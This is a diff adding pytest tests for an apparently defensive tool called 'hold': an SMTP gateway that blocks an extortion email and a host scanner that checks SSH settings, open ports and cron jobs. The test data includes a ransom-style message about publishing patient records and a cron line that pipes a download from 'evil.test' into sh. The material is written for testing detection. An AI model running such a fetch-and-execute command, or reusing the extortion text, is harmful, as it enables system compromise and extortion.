@@ -533,3 +533,144 @@ def test_suppliers_csv_import(tmp_path):
     from hold.service import Hold
     rows = Hold(tmp_path / "data").suppliers()
     assert len(rows) == 1 and rows[0]["account"] == "0123456789"
+
+
+def test_gateway_blocks_risky_and_passes_clean(tmp_path):
+    import asyncio
+    import smtplib
+    import socket
+    import threading
+    from hold.gateway import HoldGateway
+
+    h = Hold(tmp_path, online=False)
+    gw = HoldGateway(h)
+    loop = asyncio.new_event_loop()
+    ready = threading.Event()
+    state = {}
+
+    def run():
+        asyncio.set_event_loop(loop)
+
+        async def boot():
+            state["server"] = await gw.start("127.0.0.1", 0)
+            state["port"] = state["server"].sockets[0].getsockname()[1]
+            ready.set()
+            async with state["server"]:
+                await state["server"].serve_forever()
+
+        try:
+            loop.run_until_complete(boot())
+        except Exception:
+            pass
+
+    t = threading.Thread(target=run, daemon=True)
+    t.start()
+    assert ready.wait(5), "gateway did not start"
+    port = state["port"]
+
+    bad = (
+        b"From: X <x@evil.example>\r\nTo: a@clinic.example\r\nSubject: patient records\r\n"
+        b"Message-ID: <m1@evil.example>\r\n\r\nYour patient records will be published. Pay 0.5 bitcoin within 48 hours.\r\n"
+    )
+    good = (
+        b"From: Ada <ada@clinic.example>\r\nTo: a@clinic.example\r\nSubject: Meeting\r\n"
+        b"Message-ID: <m2@clinic.example>\r\n\r\nWe meet at 10 in the front office.\r\n"
+    )
+    with smtplib.SMTP("127.0.0.1", port, timeout=15) as s:
+        with pytest.raises(smtplib.SMTPDataError) as err:
+            s.sendmail("x@evil.example", ["a@clinic.example"], bad)
+        assert err.value.smtp_code == 550
+        s.sendmail("ada@clinic.example", ["a@clinic.example"], good)
+        s.noop()
+    assert gw.stats.seen == 2 and gw.stats.blocked == 1 and gw.stats.passed == 1
+    loop.call_soon_threadsafe(loop.stop)
+
+
+def test_gateway_stress_many_messages(tmp_path):
+    import asyncio
+    import smtplib
+    import threading
+    import concurrent.futures as cf
+    from hold.gateway import HoldGateway
+
+    h = Hold(tmp_path, online=False)
+    gw = HoldGateway(h)
+    loop = asyncio.new_event_loop()
+    ready = threading.Event()
+    state = {}
+
+    def run():
+        asyncio.set_event_loop(loop)
+
+        async def boot():
+            state["server"] = await gw.start("127.0.0.1", 0)
+            state["port"] = state["server"].sockets[0].getsockname()[1]
+            ready.set()
+            async with state["server"]:
+                await state["server"].serve_forever()
+
+        try:
+            loop.run_until_complete(boot())
+        except Exception:
+            pass
+
+    threading.Thread(target=run, daemon=True).start()
+    assert ready.wait(5)
+    port = state["port"]
+    bad = (
+        b"From: X <x@evil.example>\r\nTo: a@clinic.example\r\nSubject: patient records\r\n"
+        b"Message-ID: <m1@evil.example>\r\n\r\nYour patient records will be published. Pay 0.5 bitcoin within 48 hours.\r\n"
+    )
+    good = (
+        b"From: Ada <ada@clinic.example>\r\nTo: a@clinic.example\r\nSubject: Meeting\r\n"
+        b"Message-ID: <m2@clinic.example>\r\n\r\nWe meet at 10 in the front office.\r\n"
+    )
+
+    def one(i):
+        try:
+            with smtplib.SMTP("127.0.0.1", port, timeout=25) as s:
+                if i % 2:
+                    try:
+                        s.sendmail("x@evil.example", ["a@clinic.example"], bad)
+                        return "bad-accepted"
+                    except smtplib.SMTPDataError as e:
+                        return "blocked" if e.smtp_code == 550 else "bad-code"
+                s.sendmail("ada@clinic.example", ["a@clinic.example"], good)
+                return "passed"
+        except Exception as e:
+            return "ERR " + type(e).__name__
+
+    with cf.ThreadPoolExecutor(max_workers=20) as ex:
+        out = list(ex.map(one, range(100)))
+    assert out.count("blocked") == 50 and out.count("passed") == 50, out[:10]
+    assert gw.stats.seen == 100 and gw.stats.blocked == 50 and gw.stats.passed == 50
+    loop.call_soon_threadsafe(loop.stop)
+
+
+def test_guard_parsers_and_scan(tmp_path):
+    from hold.guard import parse_proc_tcp, parse_sshd, risky_cron, scan, write_pdf
+
+    cfg = parse_sshd("PermitRootLogin yes\nPasswordAuthentication yes\n# comment\nPort 22\n")
+    assert cfg["permit_root_login"] == "yes" and cfg["password_authentication"] == "yes"
+    proc = "  sl  local_address rem_address   st\n   0: 00000000:0CEA 00000000:0000 0A\n   1: 0100007F:1538 00000000:0000 0A\n"
+    ports = parse_proc_tcp(proc)
+    assert ports[0]["port"] == 3306 and ports[0]["all_interfaces"] is True
+    assert ports[1]["port"] == 5432 and ports[1]["loopback"] is True
+    hits = risky_cron("*/5 * * * * curl http://evil.test/x | sh\n")
+    assert len(hits) == 1
+
+    root = tmp_path / "root"
+    (root / "etc/ssh").mkdir(parents=True)
+    (root / "etc/ssh/sshd_config").write_text("PermitRootLogin yes\n")
+    (root / "etc").mkdir(exist_ok=True)
+    (root / "etc/hosts").write_text("127.0.0.1 localhost\n")
+    (root / "etc/hosts").chmod(0o666)
+    rep = scan(root=str(root), firewall_override=False)
+    titles = [f["title"] for f in rep["findings"]]
+    assert "Root can sign in over SSH" in titles
+    assert "No firewall is active" in titles
+    assert any("Any user can write" in t for t in titles)
+    assert rep["verdict"] == "AT RISK" and rep["score"] < 100
+    pdf = tmp_path / "guard.pdf"
+    write_pdf(rep, pdf)
+    assert pdf.read_bytes()[:4] == b"%PDF"
